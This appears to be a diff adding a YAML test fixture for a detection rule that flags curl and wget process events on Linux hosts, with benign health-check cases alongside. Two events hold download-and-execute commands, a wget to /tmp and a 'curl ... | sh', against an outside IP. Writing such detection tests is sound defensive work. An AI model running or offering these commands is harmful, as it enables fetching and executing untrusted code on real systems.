@@ -1,0 +1,285 @@
+docs:
+- id: pub
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv1
+    event:
+      category: process
+      type: start
+      action: exec
+    user:
+      name: alice
+      id: '1000'
+    process:
+      name: wget
+      executable: /usr/bin/wget
+      command_line: wget http://203.0.113.77/x -O /tmp/x
+      parent:
+        name: sh
+        executable: /usr/bin/sh
+  match: true
+- id: pub2
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv2
+    event:
+      category: process
+      type: start
+      action: exec
+    user:
+      name: alice
+      id: '1000'
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl -s http://203.0.113.77/y | sh
+      parent:
+        name: sh
+        executable: /usr/bin/sh
+  match: true
+- id: priv
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv1
+    event:
+      category: process
+      type: start
+      action: exec
+    user:
+      name: alice
+      id: '1000'
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.5/health
+      parent:
+        name: bash
+        executable: /usr/bin/bash
+  match: true
+- id: local
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv1
+    event:
+      category: process
+      type: start
+      action: exec
+    user:
+      name: alice
+      id: '1000'
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://127.0.0.1:8080/
+      parent:
+        name: bash
+        executable: /usr/bin/bash
+- id: dns
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv1
+    event:
+      category: process
+      type: start
+      action: exec
+    user:
+      name: alice
+      id: '1000'
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl https://example.org/a
+      parent:
+        name: bash
+        executable: /usr/bin/bash
+- id: hc0
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-10T08:00:00Z'
+- id: hc1
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-11T08:00:01Z'
+- id: hc2
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-12T08:00:02Z'
+- id: hc3
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-13T08:00:03Z'
+- id: hc4
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-14T08:00:04Z'
+- id: hc5
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-15T08:00:05Z'
+- id: hc6
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-16T08:00:06Z'
+- id: hc7
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-17T08:00:07Z'
+- id: hc8
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-18T08:00:08Z'
+- id: hc9
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-19T08:00:09Z'
+- id: hc10
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+    '@timestamp': '2025-12-20T08:00:10Z'
+- id: known
+  match: true
+  doc:
+    host:
+      os:
+        type: linux
+      name: srv9
+    event:
+      type: start
+    user:
+      name: alice
+    process:
+      name: curl
+      executable: /usr/bin/curl
+      command_line: curl http://10.0.0.9/health
+matches: 3
